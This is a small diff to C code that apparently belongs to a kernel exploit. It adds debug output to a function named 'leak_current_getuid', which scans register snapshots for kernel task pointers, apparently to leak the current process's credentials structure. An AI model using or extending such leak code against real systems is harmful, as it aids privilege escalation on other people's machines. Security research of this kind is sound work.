@@ -945,6 +945,8 @@ static int leak_current_getuid(uint64_t g_text, uint64_t *out)
         if (off > 0x18) continue;
         window++;
         if (off != 4 && off != 8) continue;
+        if (window <= 24) printf("[getuid-raw] off=0x%llx x8=0x%llx\n",
+                                 (unsigned long long)off, (unsigned long long)rs[i].x8);
         v = rs[i].x8;
         if (!is_task_ptr(v)) continue;
         for (k = 0; k < nv; k++) if (vals[k] == v) break;
